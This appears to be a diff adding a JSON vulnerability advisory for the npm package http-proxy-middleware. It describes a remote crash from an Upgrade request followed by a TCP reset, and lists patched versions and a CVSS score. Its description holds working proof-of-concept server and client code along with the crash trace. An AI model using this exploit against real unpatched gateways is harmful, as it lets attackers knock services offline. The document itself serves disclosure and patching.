@@ -1,0 +1,92 @@
+{
+  "Severity": "HIGH",
+  "UpdatedAt": "2026-12-01T18:41:11Z",
+  "Package": {
+    "Ecosystem": "NPM",
+    "Name": "http-proxy-middleware"
+  },
+  "Advisory": {
+    "DatabaseId": 545008,
+    "Id": "GSA_kwCzR0hTQS1odnA1LTNtcmctcTVoZ84ACFDw",
+    "GhsaId": "GHSA-hvp5-3mrg-q5hg",
+    "References": [
+      {
+        "Url": "https://github.com/chimurai/http-proxy-middleware/security/advisories/GHSA-hvp5-3mrg-q5hg"
+      },
+      {
+        "Url": "https://nvd.nist.gov/vuln/detail/CVE-2026-140102"
+      },
+      {
+        "Url": "https://github.com/chimurai/http-proxy-middleware/pull/1328"
+      },
+      {
+        "Url": "https://github.com/chimurai/http-proxy-middleware/pull/1329"
+      },
+      {
+        "Url": "https://github.com/chimurai/http-proxy-middleware/pull/1330"
+      },
+      {
+        "Url": "https://github.com/chimurai/http-proxy-middleware/commit/386bed662facba30c5602ca211a5399f09cdd715"
+      },
+      {
+        "Url": "https://github.com/chimurai/http-proxy-middleware/commit/6911b4daefaa138767d4e4c35302b6dea2e2b64a"
+      },
+      {
+        "Url": "https://github.com/chimurai/http-proxy-middleware/commit/c82e123f831bae1f46d1d06d9c035e385771b7b9"
+      },
+      {
+        "Url": "https://github.com/chimurai/http-proxy-middleware/releases/tag/v2.0.12"
+      },
+      {
+        "Url": "https://github.com/chimurai/http-proxy-middleware/releases/tag/v3.0.11"
+      },
+      {
+        "Url": "https://github.com/chimurai/http-proxy-middleware/releases/tag/v4.2.2"
+      },
+      {
+        "Url": "https://github.com/advisories/GHSA-hvp5-3mrg-q5hg"
+      }
+    ],
+    "Identifiers": [
+      {
+        "Type": "GHSA",
+        "Value": "GHSA-hvp5-3mrg-q5hg"
+      },
+      {
+        "Type": "CVE",
+        "Value": "CVE-2026-140102"
+      }
+    ],
+    "Description": "### Proof of concept\n\n1. run `gateway.js`\n```js\nimport http from \"http\";\nimport { createProxyMiddleware } from \"http-proxy-middleware\";\n\nconst neverTrigger = () =\u003e console.log(\"neverTrigger\");\n\nconst proxy = createProxyMiddleware({\n  target: \"http://example.com\",\n  pathFilter: \"/ws\",\n  ws: true,\n  on: { error: neverTrigger }\n});\nconst server = http.createServer((req, res) =\u003e proxy(\n  req,\n  res,\n  () =\u003e res.writeHead(404).end()\n));\nserver.on(\"upgrade\", proxy.upgrade);\nserver.on(\"error\", neverTrigger);\nserver.on(\"clientError\", neverTrigger);\nserver.listen(5056, \"127.0.0.1\");\n```\n2. run `client.js`\n```js\nimport net from \"net\";\n\nconst socket = net.connect(5056, \"127.0.0.1\", () =\u003e {\n  socket.write(\"GET / HTTP/1.1\\r\\nHost: 127.0.0.1\\r\\nConnection: Upgrade\\r\\nUpgrade: websocket\\r\\n\\r\\n\");\n  setTimeout(() =\u003e socket.resetAndDestroy(), 100);\n});\n```\n3. gateway process crash\n```\nnode:events:505\n    throw er; // Unhandled 'error' event\n    ^\n\nError: read ECONNRESET\n    at TCP.onStreamRead (node:internal/stream_base_commons:221:20)\nEmitted 'error' event on Socket instance at:\n    at emitErrorNT (node:internal/streams/destroy:170:8)\n    at emitErrorCloseNT (node:internal/streams/destroy:129:3)\n    at process.processTicksAndRejections (node:internal/process/task_queues:90:21) {\n  errno: -54,\n  code: 'ECONNRESET',\n  syscall: 'read'\n}\n\nNode.js v24.22.3\n```\n\n### Impact\n\nA remote unauthenticated attacker can crash the whole gateway process with a single `Upgrade` request and a TCP RST, even when `on.error` and the server's `error` and `clientError` events are all handled.",
+    "Origin": "UNSPECIFIED",
+    "PublishedAt": "2026-12-01T18:41:09Z",
+    "Severity": "HIGH",
+    "Summary": "http-proxy-middleware: Unauthenticated remote gateway crash via an `Upgrade` request to a path outside `pathFilter` followed by a TCP RST (ws: true)",
+    "UpdatedAt": "2026-12-01T18:41:11Z",
+    "WithdrawnAt": "",
+    "CVSS": {
+      "Score": 7.5,
+      "VectorString": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:H"
+    }
+  },
+  "Versions": [
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "4.2.2"
+      },
+      "VulnerableVersionRange": "\u003e= 4.0.0-beta.0, \u003c 4.2.2"
+    },
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "3.0.11"
+      },
+      "VulnerableVersionRange": "\u003e= 3.0.0-beta.0, \u003c 3.0.11"
+    },
+    {
+      "FirstPatchedVersion": {
+        "Identifier": "2.0.12"
+      },
+      "VulnerableVersionRange": "\u003e= 0.8.0, \u003c 2.0.12"
+    }
+  ]
+}
